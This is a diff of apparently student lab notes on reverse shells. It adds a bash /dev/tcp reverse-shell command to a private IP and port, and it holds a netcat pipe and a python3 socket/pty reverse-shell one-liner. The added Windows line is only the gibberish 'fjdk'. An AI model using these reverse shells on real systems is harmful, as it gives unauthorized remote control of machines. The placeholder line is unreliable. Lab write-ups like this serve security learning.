@@ -11,8 +11,9 @@ A reverse shell is a shell session established on a connection that is initiated
 * You can use a simple bash command to send the request to the listener
   * `/bin/sh | nc <address> <port>`
 * For this lab I created a bash script and uploaded it to the server. The code in the script was:
-  * 
+  * `/bin/bash -i >& /dev/tcp/10.0.99.132/4449 0>&1`
 * I also used a python one-liner:
   * `python3 -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.0.0",4449));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")'`
-* For our Windows machine we used 
+* For our Windows machine I used the following in CMD:
+  * fjdk
 
